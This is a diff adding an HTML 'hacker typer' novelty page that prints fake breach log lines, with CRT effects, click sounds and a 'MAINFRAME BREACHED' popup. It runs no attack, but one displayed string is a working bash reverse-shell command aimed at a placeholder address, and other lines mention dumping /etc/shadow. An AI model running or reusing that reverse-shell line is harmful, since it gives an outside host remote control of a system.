@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>MAINFRAME_BREACH</title>
+    <style>
+        /* Core Reset & Performance Optimization */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            user-select: none;
+            -webkit-touch-callout: none;
+        }
+        html, body {
+            background-color: #030a05;
+            color: #39ff14;
+            font-family: 'Courier New', Courier, monospace;
+            overflow: hidden;
+            width: 100%;
+            height: 100%;
+            position: relative;
+        }
+
+        /* CRT Screen Simulation Overlay */
+        body::before {
+            content: " ";
+            display: block;
+            position: absolute;
+            top: 0; left: 0; bottom: 0; right: 0;
+            background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.25) 50%),
+                        linear-gradient(90deg, rgba(255, 0, 0, 0.06), rgba(0, 255, 0, 0.02), rgba(0, 0, 255, 0.06));
+            z-index: 5;
+            background-size: 100% 4px, 6px 100%;
+            pointer-events: none;
+        }
+
+        /* Screen Flicker Vignette */
+        body::after {
+            content: " ";
+            display: block;
+            position: absolute;
+            top: 0; left: 0; bottom: 0; right: 0;
+            background: radial-gradient(circle, rgba(0,0,0,0) 60%, rgba(0,0,0,0.8) 100%);
+            z-index: 6;
+            pointer-events: none;
+            animation: monitor-flicker 0.15s infinite;
+        }
+
+        /* High-Perf Terminal Wrapper */
+        #monitor {
+            width: 100%;
+            height: 100%;
+            padding: 25px;
+            overflow: hidden;
+            position: relative;
+            z-index: 2;
+            display: flex;
+            flex-direction: column;
+            justify-content: flex-end;
+            will-change: transform;
+            transform: translate3d(0,0,0);
+        }
+
+        #output-buffer {
+            font-size: 13px;
+            line-height: 1.5;
+            font-weight: bold;
+            white-space: pre-wrap;
+            word-break: break-all;
+            text-shadow: 0 0 8px rgba(57, 255, 20, 0.75);
+            max-height: 100%;
+        }
+
+        #output-buffer::after {
+            content: "█";
+            animation: cursor-blink 1s steps(2, start) infinite;
+            text-shadow: 0 0 10px #39ff14;
+        }
+
+        /* Premium Modular Modal Alert */
+        #alert-modal {
+            display: none;
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%) scale(0.9);
+            background: rgba(2, 15, 4, 0.95);
+            border: 2px solid #39ff14;
+            padding: 40px;
+            z-index: 10;
+            text-align: center;
+            box-shadow: 0 0 30px rgba(57, 255, 20, 0.4);
+            will-change: transform, opacity;
+            transition: transform 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275), opacity 0.3s ease;
+            opacity: 0;
+        }
+
+        #alert-modal.active {
+            display: block;
+            transform: translate(-50%, -50%) scale(1);
+            opacity: 1;
+        }
+
+        .glitch-text {
+            font-size: 22px;
+            letter-spacing: 2px;
+            animation: text-glitch 1s infinite;
+        }
+
+        /* Animations */
+        @keyframes cursor-blink { to { visibility: hidden; } }
+       
+        @keyframes monitor-flicker {
+            0% { opacity: 0.98; }
+            50% { opacity: 1; }
+            100% { opacity: 0.99; }
+        }
+
+        @keyframes text-glitch {
+            0%, 100% { text-shadow: 0 0 8px #39ff14; }
+            50% { text-shadow: -2px 0 #ff0055, 2px 0 #00ffff, 0 0 12px #39ff14; }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="monitor">
+        <div id="output-buffer">LOG: ASYNC_INITIALIZE_CORE_SYS...
+[CRITICAL] SEGMENT_NEURAL_LINK READY.
+[SYSTEM] INTERCEPT PROTOCOL ACTIVE.
+[TAP ANYWHERE TO TRANSMIT OVERRIDE DATA]
+
+</div>
+    </div>
+
+    <div id="alert-modal">
+        <div class="glitch-text">⚠️ MAINFRAME BREACHED ⚠️</div>
+        <div style="font-size: 11px; margin-top: 15px; color: #88ff88;">ROOT ACCESS ACQUIRED // DISCONNECTING INTERCEPT</div>
+    </div>
+
+    <script>
+        const buffer = document.getElementById('output-buffer');
+        const modal = document.getElementById('alert-modal');
+        const monitor = document.getElementById('monitor');
+
+        // Web Audio Synth Engine (Zero external files needed)
+        let audioCtx = null;
+        function initAudio() {
+            if (!audioCtx) {
+                audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+            }
+        }
+
+        function playClick() {
+            if (!audioCtx) return;
+           
+            // Create audio nodes
+            const osc = audioCtx.createOscillator();
+            const gain = audioCtx.createGain();
+           
+            osc.connect(gain);
+            gain.connect(audioCtx.destination);
+           
+            // High-pitched mechanical terminal beep settings
+            osc.type = 'sine';
+            osc.frequency.setValueAtTime(1200, audioCtx.currentTime);
+            osc.frequency.exponentialRampToValueAtTime(400, audioCtx.currentTime + 0.04);
+           
+            // Ultra-short envelope for click sound
+            gain.gain.setValueAtTime(0.08, audioCtx.currentTime);
+            gain.gain.exponentialRampToValueAtTime(0.001, audioCtx.currentTime + 0.04);
+           
+            osc.start();
+            osc.stop(audioCtx.currentTime + 0.04);
+        }
+
+        const payloads = [
+            "// Establishing secure handshake via TLS 1.3...\n",
+            "HOST: sec_core.mainframe.internal\n",
+            "⚠️ FIREWALL DETECTED: IronClad v8.4.1\n",
+            "[DUMP] Register state: RAX=00000000004005d0 RBX=0000000000000000\n",
+            "[DUMP] RCX=00007ffff7af2120 RDX=00007ffff7af2140 RSI=0000000000000001\n",
+            "// Injecting buffer overflow payload (2048 bytes x86 NOP sled)\n",
+            ">> [STACK_POINTER_MISALIGNMENT_TRIGGERED]\n",
+            "// Hijacking thread control execution flow...\n",
+            "SUCCESS: EIP overwritten at offset 512.\n",
+            "Loading payload shellcode: /bin/sh -i >& /dev/tcp/13.37.13.37/4444 0>&1\n",
+            "[!] Exploit payload dispatched. Awaiting callback loop...\n",
+            "[*] Incoming connection established from root@sys_core\n",
+            "STDOUT: UID=0(root) GID=0(root) GROUPS=0(root)\n",
+            "// Downloading encrypted master database logs...\n",
+            "[=...................] 5% - Pulling /etc/shadow\n",
+            "[===.................] 18% - Cracking SHA-512 crypt hashes\n",
+            "[========............] 42% - Extracting private RSA master keychains\n",
+            "[=============.......] 68% - Bypassing localized audit daemons\n",
+            "[====================] 100% - Core data synchronization complete.\n"
+        ];
+
+        let index = 0;
+        let tapStreak = 0;
+        let isModalActive = false;
+
+        function renderHackStep() {
+            if (isModalActive) return;
+
+            initAudio(); // Initialize audio context on first touch
+            playClick(); // Play the synthesized click
+
+            // Append text smoothly
+            buffer.innerText += payloads[index];
+            index = (index + 1) % payloads.length;
+            tapStreak++;
+
+            // Prevent DOM memory bloat on mobile
+            const currentLines = buffer.innerText.split('\n');
+            if (currentLines.length > 30) {
+                buffer.innerText = currentLines.slice(currentLines.length - 30).join('\n');
+            }
+
+            // Screen shake kickback effect
+            monitor.style.transform = `translate3d(${(Math.random() - 0.5) * 3}px, ${(Math.random() - 0.5) * 3}px, 0)`;
+            setTimeout(() => monitor.style.transform = 'translate3d(0,0,0)', 40);
+
+            // Trigger Modal Event
+            if (tapStreak >= 20) {
+                isModalActive = true;
+                modal.classList.add('active');
+               
+                setTimeout(() => {
+                    modal.classList.remove('active');
+                    isModalActive = false;
+                    tapStreak = 0;
+                    buffer.innerText += "\n\n[*] SESSION RESET. Target monitoring logs flushed.\n\n";
+                }, 3500);
+            }
+        }
+
+        // Handle touch inputs flawlessly on mobile
+        document.body.addEventListener('touchstart', (e) => {
+            e.preventDefault();
+            renderHackStep();
+        }, { passive: false });
+
+        document.body.addEventListener('click', (e) => {
+            renderHackStep();
+        });
+    </script>
+</body>
+</html>
